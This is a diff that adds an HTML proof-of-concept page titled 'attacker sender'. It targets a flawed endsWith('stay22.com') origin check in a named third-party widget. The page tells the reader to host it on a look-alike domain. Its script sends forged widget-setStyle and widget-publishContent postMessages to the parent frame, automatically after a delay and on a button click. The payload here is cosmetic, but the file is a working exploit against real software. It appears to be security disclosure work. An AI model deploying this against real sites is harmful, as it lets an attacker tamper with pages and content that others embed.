@@ -1,0 +1,19 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>attacker sender</title></head>
+<body>
+<p>Attacker sender. Host this file on a domain ending in stay22.com that Stay22 does not own, for example notstay22.com. Origin of this page is what processPostMessage checks with endsWith("stay22.com") and no dot.</p>
+<button id="send">Send widget-setStyle + widget-publishContent to parent</button>
+<pre id="log"></pre>
+<script>
+var L=document.getElementById('log');
+function log(x){L.textContent+=x+'\n'}
+log('origin='+location.origin);
+function send(){
+  var msgs=[{action:'widget-setStyle',payload:{widgetId:'pocwidget1',params:[{key:'outline',value:'5px solid red'},{key:'opacity',value:'0.5'},{key:'transform',value:'rotate(2deg)'}]}},
+            {action:'widget-publishContent',payload:{force:true}}];
+  msgs.forEach(function(m){log('SEND parent '+JSON.stringify(m));parent.postMessage(m,'*')});
+}
+document.getElementById('send').onclick=send;
+setTimeout(send,2500);
+</script>
+</body></html>
